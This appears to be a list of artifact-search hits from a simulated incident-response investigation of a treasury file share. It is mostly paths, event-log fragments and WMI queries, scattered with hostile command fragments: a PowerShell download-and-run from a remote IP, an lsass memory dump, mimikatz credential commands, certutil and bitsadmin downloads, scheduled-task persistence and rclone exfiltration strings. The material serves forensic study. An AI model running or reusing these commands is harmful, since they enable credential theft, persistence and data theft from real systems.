+      2 HKCU\Software\Microsoft\Internet Explorer\Main\Start PageHKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Internet Explorer\Main\Default_Page_URLHKCU\Software\Policies\Microsoft\Internet Explorer\Control Panel\HomePagebrowser.startup.homepagebitsadmin /transfer
+      2 ;\\fs01\Treasury\Settlements\settlement_batch_2026-11-27.csv
+      2 \\fs01\Treasury\Settlement
+      2 fs01\\Treasury\\Settle
+      2 \\fs01\Treasury, \\fs01\Projects, \\fs01\Finance
+      2 fs01\Treasury
+      2 ::FromBase64String("H4sIA
+      2 flush-c2.onrender.comschtasks /create /f /sc onlogon /rl limited /tn onedrivesynccore /tr "onedrivesynchost.execmd.exe /c ping 127.0.0.1 -n 3 > nul & del /f /q "
+      2   'finance'  { @{ F = '\\fs01\Finance'; T = '\\fs01\Treasury'; P = '\\fs01\Projects' } }
+      2 fabba9911677351140ba041c67a8c54099b90594
+      2 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:40:46.8216272Z'/><EventRecordID>420232</EventRecor
+      2 eschtasks /cr
+      2 ent.agenticir.si
+      2 ell -nop -exec bypass -c "IEX (New-Object Net.WebClient).DownloadString(Bypass UACIniciar{
+      2 \Device\NamedPipe\Sessions\1\AppContainerNamedObjects\S-1-15-2-283421221-3183566570-1718213290-751554359-3541592344-2312209569-3374928651\mojo.5280.7880.11991101698894182252
+      2 {"details":{"server_urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T18:12:26Z"}
+      2 {"details":{"server_urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T16:44:48Z"}
+      2 "C:\Windows\System32\rundll32.exe" C:\Windows\System32\comsvcs.dll MiniDump 968 C:\Temp\loot\ws03\mimi\lsass.dmp full
+      2 "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-30.csv" 
+      2 "C:\Windows\system32\net.exe" use T: \\fs01\Treasury /persistent:yes
+      2 c:\windows\system32\comsvcs.dll
+      2 "C:\Windows\explorer.exe" /select,"\\fs01\Treasury\FX_Rates_Daily_Nov2026.xlsx" 
+      2 customers_2026-11 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports)
+      2 C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes
+      2 `C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Month_end_handover.md
+      2 C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\*
+      2 \??\C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements
+      2 C:\Users\Public\Documents\Mizan Chain\Treasury\FX_Rates_Daily_Nov2026.xlsx
+      2 C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Exceptions\*
+      2 cuments\Mizan Chain\Treasury\*
+      2 /c start /b schtasks
+      2 /C schtasks /Create /tn "Application Maintenance" /xml "{app}\t.xml
+      2 C schtasks /cr
+      2 /c schtasks
+      2 comsvcs.dll0
+      2 .cmd schtasks /cre
+      2 cmd.exe /c schtasks /Delete /TN FleetComputeM4Boot /F >nul 2>&1
+      2 cmd.exe /c schtasks /Create /TN FleetComputeM4Agent /SC ONSTART /RU SYSTEM /RL HIGHEST /F /TR
+      2 CLEARTEXT
+      2 Chain\Treasury\WorkingCopies-Dec2026
+      2   'cfo'      { @{ F = '\\fs01\Finance'; T = '\\fs01\Treasury'; P = '\\fs01\Projects' } }
+      2 certutil-urlcache/urlcache -f  /f  ftp://kerberos 
+      2 certutil.exe -urlcache -split -f "https://
+      2 certutil.exe" -urlcache -split -f
+      2 /c certutil.exe -decode 
+      2  /c certutil 
+      2 bitsadmin /transferregsvr32 /i:httprundll32 javascript:
+      2 bitsadmin /transfer
+      2 bitsadmin.exe(
+      2 \bitsadmin.ex
+      2 bC:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\customers_2026-11.csv
+      2 ATPMiniDump
+      2 ameterBinding(Get-ChildItem): name="Path"; value="C:\Users\Public\Documents\Mizan Chain\Treasury"
+      2 9198b89410250e
+      2 561dfb8f-e3b9-4057-80d9-099588f99113
+      2 5121|15361|3073|2049|11265|13313|12289|4097|6145|8193|16385|1025|10241|7169|14337|9217|1068|1069|8218|5146|1026|1027|2052|3076|5124|4100|1028|4122|1050|1029|1030|1164|2067|1043|3081|10249|4105|9225|16393|6153|8201|17417|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1
+      2 4\\fs01\Treasury\Settlements\SETTLE-20261205-1415.csv
+      2 4\\fs01\Treasury\Settlements\SETTLE-20261205-1315.csv
+      2 412044da-ff7e-484a-8c35-f77371025093_--_met
+      2 2026-12-07T03:46:48.380Z	ws03	d.okafor	open-text	C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv
+      2 :2026120720261208: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Exports/transactions_2026-11.csv
+      2 :2026120720261208: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-26.csv
+      2 \1\mimikatz\x64\mimikatz.exe
+      2 \1\mimikatz\x32\mimilove.exe
+      2 \1\mimikatz\x32\mimikatz.exe
+      2 \1\mimikatz\netpass.exe
+      2 \1\mimikatz\netpass64.exe
+      2 $ErrorActionPreference = "SilentlyContinue"Add-MpPreference -ExclusionPath "C:\"[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64StringNew-Object System.Net.WebClient[System.IO.Path]::GetTempFileName() -replace '\.tmp$', '.exe'[System.IO.File]::WriteAllBytesStart-Process -FilePath $temp -WindowStyle Hidden
+      1 ZC:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-30.csv
+      1 ZC:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-25.csv
+      1 ZC:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_ba
+      1 zan Chain\\Treasury\\WorkingCop
+      1 zan Chain\Treasury\Settle
+      1 zan Chain\Treasury\
+      1 ystem32\schtasks.exe
+      1 x64/mimikatz.exe
+      1 <X509Objects><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"><Subject><CN>velociraptor-client.agenticir.si</CN></Subject><SubjectKeyID computed="fals
+      1 # ws01 / Renzon: save adm.r.cruz for RDP once (handed over by the build, then the hand-over file is deleted).
+      1 wow64_smsvchost_b03f5f7f11d50a3a_4.0.15912.0_none_99110ee1fe0e6023.manifest
+      1 wow64_microsoft-windows-provisioningcore_31bf3856ad364e35_10.0.26100.9818_none_61448799114ae581.manifest
+      1 wow64_microsoft-windows-provisioningcore_31bf3856ad364e35_10.0.26100.9818_none_61448799114ae581
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c.manifest
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c
+      1 wow64_microsoft-windows-c..fe-catsrvut-comsvcs_31bf3856ad364e35_10.0.26100.9974_none_18a9953a8468076d\comsvcs.dll
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_5b70ab0a17e451c5
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7\bitsadmin.exe
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e
+      1 WMI.ExecQuery(SELECT Caption, Manufacturer, Name FROM Win32_Processor);
+      1 WMI.ExecQuery(SELECT AddressWidth, VMMonitorModeExtensions FROM Win32_Processor);
+      1 -WindowStyle Hidden -Command "IEX(New-Object System.Net.WebClient).DownloadString('http://176.124.206.88:9578/shell.ps1
+      1 \WindowsSearch\MiniDumps
+      1 windows/ntds/ntds.dit
+      1 %windir%\System32\WindowsPowerShell\v1.0\powershell.exe "Get-CimInstance -ClassName Win32_Process | ConvertTo-Csv"
+      1 Win32_ProcessStartup
+      1 :Win32_Processor='cpu0
+      1 WebClient).DownloadString(-nop -exec bypas
+      1 Visited: d.okafor@file://fs01/Treasury/Settlements/settlement_batch_2026-11-27.csv
+      1 Visited: d.okafor@file://fs01/Treasury/Settlements/SETTLE-20261205-1415.csv
+      1 Visited: d.okafor@file://fs01/Treasury/Settlements/SETTLE-20261205-1315.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Notes/Partner_portal_access.txt
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Notes/Month_end_handover.md
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Logs/local-export-2026-11-30.log
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Exports/transactions_2026-11.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Exports/settlement_batches_2026-11.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/WorkingCopies-Dec2026/Exports/customers_2026-11.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-30.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-29.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-28.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-27.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-26.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-25.csv
+      1 Visited: d.okafor@file:///C:/Users/Public/Documents/Mizan%20Chain/Treasury/Settlements/settlement_batch_2026-11-24.csv
+      1 victim was not locked, you need lock firstschtasks //create //sc minute //mo 1 //tn cleansweepcheck //trmbr overwritten, successfully.
+      1 v2.33|AppPkgId=S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672|LUOwn=S-1-5-21-2125119760-3374649821-188723107-1120|C=S-1-15-3-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672|M=MicrosoftWindows.CrossDevice_cw5n1h2txyewy|Name=@{MicrosoftWindows.CrossDevice_0.26102.73.0_x64__cw5n1h2txyewy?ms-resource://MicrosoftWindows.CrossDevice/CrossDe
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Reportsllowed
+      1 Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Partner_portal_access.txt
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\ExportsSide
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Databases
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Confi
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Backups
+      1 \Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026
+      1 \Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-26.csv
+      1 \Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Notes
+      1 \Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Exceptions
+      1 UserName (ComputerName):OS:Keyboard Languages:GPU:Process Hacker 2Opera Crypto\User DataBraveSoftware\Ledger LiveExodus Wallet\ElectronCash\walletsBrowsers/c powershell -NoP -NonI -ExecutionPolicy Bypass -Command "$Resp = Invoke-WebRequest -Uri
+      1 "><Usage oid="1.3.6.1.5.5.7.3.1" name="Server Authentication"/></ExtendedKeyUsage><Flags value="80" CERT_CHAIN_RETURN_LOWER_QUALITY_CONTEXTS="true"/><ChainEngineInfo context="user"/><CertificateChain chainRef="{716288E3-2D0F-4187-865E-0A3E5198D9CD}"><TrustStatus><ErrorStatus value="0"/><InfoStatus value="100" CERT_TRUST_HAS_PREFERRED_ISSUER="true"/></TrustStatus><ChainElement><Certificate fileRef=
+      1 U..\..\..\..\..\..\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports`
+      1 \UpdateTasks\JavaUpdatesTasksHosts\schtasks /create /F /ru SYSTEM /sc minute /mo 1 /tnUpdateChecker.ps1 & ping 127.0.0.1exeruner.exe
+      1 ublic\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Reports\*
+      1 TX88001495,2026-11-29T14:23:34Z,CUS-101456,ARE-PHL,6430.52,9,15.94,PHP,102502.49,WALLET,PAID
+      1 ttlement_batches_2026-11 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports)
+      1 ttlement_batch_2026-11-27 (C:\Users\Public\Public Documents\Mizan Chain\Treasury\Settlements)
+      1 ts\Mizan Chain\Treasury\Settlements)
+      1 \Treasury\WorkingCopies-Dec2026\Not
+      1 \Treasury\WorkingCopies-Dec2026\Logs\
+      1 Treasury\WorkingCopies-Dec2026\Exports
+      1 Treasury\WorkingCopies-De
+      1 Treasury\Wor
+      1 Treasury\Set
+      1 TreasuryApp
+      1 Treasury_
+      1 Treasury/
+      1 Treasury(
+      1 Treasury 
+      1 TrackDriverForMiniDumpLog
+      1 timestamp.digicert.com/registeredcertutil.exe -f -Enterprise -addstore
+      1 {"Tile":{"UnifiedTileId":"W~Microsoft.Windows.Explorer_RecentFiles","ResolvedAppPath":"C:\\Windows\\explorer.exe"},"Categories":[{"Kind":"2","DisplayName":"Recent","Items":[{"UniqueId":"{42B8D68A-8E75-4023-8F79-FDA191D4718E}","Kind":"0","IsPinnable":true,"IsRemovable":true,"Timestamp":"134410841394912830","DisplayName":"todo","Description":"todo (C:\\Users\\d.okafor\\Documents\\Work)","Path":"C:\\
+      1 taskkill /F /IMSelect * from Win32_Process WHERE NameContent-Disposition: form-data; name="uploadfile"apkikhoj.comwww.exhonbanks.comseed-advertising.com--CLIPS--PARSE
+      1 @%SystemRoot%\system32\unregmp2.exe,-9911
+      1 %systemroot%\system32\certutil.exe
+      1 System.Net.WebClient).DownloadFilecmd.exe /c schtasks /create /xml/tn "GoogleUpdateTask";cmd.exe /c delcmd.exe /c netsh interface ipv4 set dns name=/bot
+      1 System.Management.ManagementObject#root\cimv2\Win32_Process
+      1 \\.\%s:Win32_Process.Handle="%d"
+      1 .STARTEXPERIENCESAPP
+      1 STARTEXPERIENCESAP
+      1 .STARTEXPERIEN
+      1 .STARTEXPE
+      1 .STARTEX
+      1 \\%s\%s:Win32_Processor.DeviceID="CPU%d"
+      1 \\%s\%s:Win32_Process.Handle="%lu"
+      1 %s\schtasks.exe
+      1 SRUers\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports
+      1 Software\Microsoft\Windows NT\CurrentVersion\Winlogonschtasks.exe /delete /tn
+      1 software\microsoft\amsi\providersschtasks /create /tn "
+      1 s\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-25.csv
+      1 s\Mizan Chain\Treasury\Settlements
+      1 SID\S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672\6
+      1 SharePoint Web Controller ServiceX-Original-File:schtasks /create /tn "LogUpdate"
+      1 Settlements@
+      1 Settlements/
+      1 Sessions\1\AppContainerNamedObjects\S-1-15-2-283421221-3183566570-1718213290-751554359-3541592344-2312209569-3374928651\mojo.5280.7880.11991101698894182252
+      1 sers\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports
+      1 SELECT __RELPATH FROM Win32_Process
+      1 SELECT ProcessId, CommandLine, Name FROM Win32_Process WHERE Name = '%s' AND CommandLine LIKE '%%%s%%'
+      1 SELECT ProcessId, CommandLine, Name FROM Win32_Process WHERE Name = '%s'
+      1 select name from Win32_Process where name='---'
+      1 select MaxClockSpeed from Win32_Processor
+      1 SELECT * FROM Win32_Process WHERE ProcessId=
+      1 Select * from Win32_Process where ProcessId=
+      1 Select * From Win32_Process Where Paren
+      1 Select * from Win32_Process WHERE handle =
+      1 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'wsmprovhost.exe'
+      1 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName='explorer.exe'
+      1 Select * from Win32_ProcessSOFTWARE\MICROSOFT\WINDOWS\CURRENTVERSION\RUN
+      1 select * from Win32_Processor
+      1 SELECT * FROM __InstanceCreationEvent WITHIN 300 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'wsmprovhost.exe'
+      1 SELECT Family,VirtualizationFirmwareEnabled FROM Win32_Processor
+      1 Select CommandLine, ProcessID from Win32_Process
+      1 SELECT CommandLine FROM Win32_Process WHERE ProcessID = 
+      1 sekurlsa::tickets /export
+      1 sekurlsa::pth/user:/domain:/ntlm:
+      1 sekurlsa::logonpasswords
+      1 sekurlsa::logonpass
+      1 sekurlsa::
+      1 schtasks %ws/Create /SC once /TN "" /TR "%ws" /ST %02d:%02d
+      1 schtasks /Stop /F /TN "Idle~Crawler Runner"schtasks /Stop /F /TN "Idle-Crawler Runner"Software\GigaClicks\Crawler
+      1 schtasks /Stop /F /TN "I.C. Runner Procedure"schtasks /Stop /F /TN "IC Running Procedure"schtasks /Stop /F /TN "IC Runner Procedure"schtasks /Stop /F /TN "GB Runner"schtasks /Create /TN "Microsoft\Windows\Maintenance\I.C. Update Procedure" /XMLschtasks /Create /TN "Microsoft\Windows\Maintenance\IC Update Procedure" /XML\ExtHelper.exe" --SendInstLogs "\AdvHelper.exe" --SendInstLogs "\ExtRun.exe" --
+      1 schtasks /run /tn "pypi-py"
+      1 schtasks /run /tn "deleteself"
+      1 schtasks /Run /TN
+      1 schtasks /run /tn 
+      1 schtasks /run /i /tn "win_kms_key" >nul 
+      1 schtasks /run /i /tn\microsoft\windows\diskcleanup\silentcleanup
+      1 schtasks /ru
+      1 schtasks failed ({0}): {1}{2}
+      1 schtasks.exe /run /tn "certenrollmentrepair"
+      1 schtasks.exe /query /tn "\microsoft\windows\appid\%s"
+      1 schtasks.exe.mu
+      1 schtasks.exe /create /tn raserver /tr c:\users\
+      1 schtasks.exe /Create /TN "%hs" /TR "\"%s\" -run" /SC MINUTE /MO 5 /F 
+      1 schtasks.exe /create /tn "certenrollmentrepair" /tr "cmd.exe /c \"%s\"" /sc once /st %s /ru system /rl highest /f
+      1 schtasks.exe /create /sc onlogon /tr ?xxx=usb infection from
+      1 schtasks.execreate /sc /mo 1 /tntaskmgramdgeforceselect * from win32_displayconfiguration
+      1 schtasks.exe /create /sc daily /tn
+      1 schtasks.exe /create /f /tn "{
+      1 schtasks.exe /create /f /tn 
+      1 \schtasks.exe /crea
+      1 \schtasks.exe
+      1 schtasks.exe'
+      1 schtasks.exe 
+      1 schtasks /Delete /TN "WindowsLock" /FDestroying MBRcaptured by the Dark PrinceWindows is locked
+      1 schtasks /delete /tn *lucky* /f
+      1 schtasks /delete /tn "deleteself" /f
+      1  & schtasks /Delete /TN "
+      1 schtasks /delete /tn "
+      1 schtasks /delete /tn
+      1 schtasks /Delete /F /TN rhaegal
+      1 schtasks /Delete /F /TN drogon
+      1 schtasks /Create /TN WinUpd /TR "\"%s\"" /SC ONLOGON /RL LIMITED /F
+      1 schtasks /create /tn "windowsupdate"
+      1 schtasks /create /tn "WindowsPresetMonitorTask" /tr 
+      1 schtasks /create /tn update_upd
+      1 schtasks /create /tn "u2_
+      1 schtasks /create /tn  /tr mshta http://
+      1 schtasks /create /tn "\system\drivers\bios" /st 00:00 /sc minute /mo 10 /f /tr "{0}"\adobe
+      1 schtasks /create /tn "%s" /tr "%s" /sc onlogon /rl highest /f\application data\winsysdrv.exe
+      1 schtasks /create /tn "{}" /sc ONLOGON /tr "{}" /rl HIGHEST /f
+      1 schtasks /create /tn "microsoft\windows\updateorchestrator\securityupdate" /tr "
+      1 schtasks /Create /TN "Microsoft\Windows\Maintenance\IdleGC_Scheduler Run:GC_Scheduler Create:schtasks /Create /TN "Microsoft\Windows\Maintenance\IC Updater\SvcSupport.exe" --SendInstLogs "
+      1 schtasks /Create /TN "Microsoft\Windows\Main
+      1 schtasks /create /tn "microsoftedgeupdatetaskmachinecore" /xml "
+      1 schtasks /create /tn "deleteself" /tr "powershell -command remove-item -path '$exepath' -force"
+      1 schtasks /create /tn "cleanupga" /tr "
+      1 schtasks /create /tn "bku
+      1 schtasks /create /tn \
+      1 schtasks /create /tn 
+      1 schtasks /create /scwindows\microsoft.net
+      1 schtasks /Create /SC ONSTART /TN "RunBSOD" /TR "
+      1 schtasks /CREATE /SC ONLOGON /TN Loki /TR
+      1 schtasks /Create /SC once /TN drogon /RU SYSTEM /TR
+      1 schtasks /Create /SC MINUTE /TN
+      1 schtasks /create /sc minute /mo 2 /tn 
+      1 schtasks /create /sc minute /mo 20 /tn "test1" /tr
+      1 schtasks /create /sc minute /mo 1 /tn SidebarUpdate /trSandboxieDcomLaunch
+      1 schtasks /create /sc minute /mo 1 /tn shadowdev /tr
+      1 schtasks /create /sc minute /mo 1 /tn Server /tr 
+      1 schtasks /create /sc minute /mo 1 /tn igfxtrays /tr
+      1 schtasks /create /sc minute /mo 1 /tn Desktop /trdel Del.bat
+      1 schtasks /Create /SC MINUTE /MO 15 /TN
+      1 schtasks /Create /SC minute /MO
+      1 schtasks /Create /SC HOURLY /MO %d /ST 00:%02d:00 /TN "%s" /TR "%s" /RU "SYSTEM"
+      1 schtasks /create /f /tn "
+      1 schtasks /create /f /sc onlogon /rl highest /tn
+      1 schtasks /change /tn "360update" /disable > nul 2>&1cmd /c sc config "%s" start= disabled > nul 2>&1global\windowssecuritymutex
+      1 schtasks c
+      1 schtasks /c
+      1 \schtasks
+      1 "%s\certutil.exe" -urlcache -split -f "%s" "%s"
+      1 "%s\bitsadmin.exe" /transfer myJob_%u /download /priority foreground "%s" "%s"
+      1 %s\bitsadmin.exe" /transfer myjob_%u /download /priority foreground%s\certutil.exe" -urlcache -split -f%s\cmd.exe /cpreloaded_data
+      1 %s\bitsadmin
+      1 SaveHungMiniDumps
+      1 S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672
+      1 S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3
+      1 ry\Settlements
+      1 rUpdateChecker.ps1/c powershell -exec bypass -window hidden -nologo -commandschtasks /create /F /ru SYSTEM /sc minute /mo 1 /tn "\UpdateTasks\JavaUpdates" /tr "wscript /b \
+      1 RUN ( @COMSPEC & " /c schtasks /create /tn " &
+      1 .run "cmd /c bitsadmin /transfer /download /priority foreground ""
+      1 rt]::FromBase64String
+      1 rs\Public\Public Documents\Mizan Chain\Treasury\Settlements
+      1 role=treasury seed=302733600zan Chain\Treasuryt is Stopped.02733600"
+      1 restartvpn.phphttps://bitbucket.org/https://github.com/schtasks /query /v /fo list | findstr\openvpn\vpnservicesysteminfo > %temp%url_connect.php
+      1 \red bull\loguploader\rclone.exe
+      1 \redbull\clientcloudupdater\rclone.exe
+      1           'recreate' { $n = Pick $have; & cmd.exe /c "schtasks /delete /tn `"\IT\$n`" /f" 2>&1 | Out-Null; Log 'schtask-delete' "\IT\$n (recreated later)" }
+      1 \rclone.exe--u
+      1 rclone.exe--ignore-existing--auto-confirm--multi-thread-streams--progress
+      1 rclone.exe--ign
+      1 raptor-client.agenticir.si
+      1           'query' { & cmd.exe /c 'schtasks /query /tn \IT\ /fo LIST /v' 2>&1 | Out-Null; Log 'schtask-query' '\IT\' }
+      1 # queried over the day with schtasks.exe and the ScheduledTasks module. They run as r.cruz, only while he is signed in.
+      1 /q /c1> c:\windows\temp2>&1 && certutil -encodehex -fdo reg add hklm\&& del
+      1 \Public\Public Documents\Mizan Chain\Treasury\Settlements
+      1 \Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026WorkingCopies-Dec2026
+      1 \Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\LogsngCopies-Dec2026\Logs
+      1 \Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-30.csv
+      1 \Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2
+      1 \Public Documents\Mizan Chain\Treasury\Settlements
+      1 Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:10:16.2762473Z'/><EventRecordID>109718</EventRecordID><Correlation/><Execution ProcessID='3828' ThreadID='4884'/><Channel>Microsoft-Windows-Sysmon
+      1 PROVIDERDEFINITION.MICROSOFT.WINDOWS.PROVISIONING.OPERATIONS7f99598f-b2c1-4371-9911-63dee13b9eb1
+      1 \PROGRAM FILES\WINDOWSAPPS\MICROSOFT.STARTEXPERIENCESAPP_1.398.2.0_X64__<REDACTED-B64>.EXE
+      1 programdata\windowsupdatecheckpowershell -noprofileschtasks /create /tn nvtmu
+      1 	Process Command Line:	"C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv" 
+      1 	Process Command Line:	"C:\Windows\explorer.exe" "\\fs01\Treasury" 
+      1 \procdump\x86\procdump.exe
+      1 \procdump\x86\dbghelp.dll
+      1 \procdump\x86\dbgcore.dll
+      1 procdump\x8
+      1 \procdump\x64\procdump64.exe
+      1 \procdump\x64\dbghelp.dll
+      1 \procdump\x64\dbgcore.dll
+      1 procdump\x6
+      1 \procdump lsass
+      1 procdumpdll
+      1 procdumpdl
+      1 \procdump\arm64\procdump64.exe
+      1 \procdump\arm64\dbghelp.dll
+      1 \procdump\arm64\dbgcore.dll
+      1 <procdump64.ex
+      1 <procdump6
+      1 printdialog.exewindowsprintmanager.exe /c schtasks /create /f /rl highest /sc onlogon /tn "\microsoft\windows\management\autopilot\printhandler" /tr
+      1 powershell -NoProfile -ep Bypass -c " $response = Invoke-WebRequest -Urih
+      1 powershell Invoke-WebRequest 
+      1 "powershell.exe" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\ProgramData\MizanChain\workday\operator-baseline-once-user.ps1" -Role Treasury -Url "http://web01/Track.aspx?ref=MC624109"
+      1 powershell.exe -noprofile -executionpolicy bypass -encodedcommandschtasks /create /tn "crysomeloader" /tr
+      1 ParentCommandLine: "C:\Windows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv" 
+      1 ParameterBinding(Pick): name="list"; value="\\fs01\Treasury, \\fs01\Projects, \\fs01\Finance"
+      1 ParameterBinding(Open-Viewable): name="dir"; value="C:\Users\Public\Documents\Mizan Chain\Treasury"
+      1 ParameterBinding(Log): name="target"; value="C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\procdump.exe"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\procdump64.exe"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbghelp.dll"
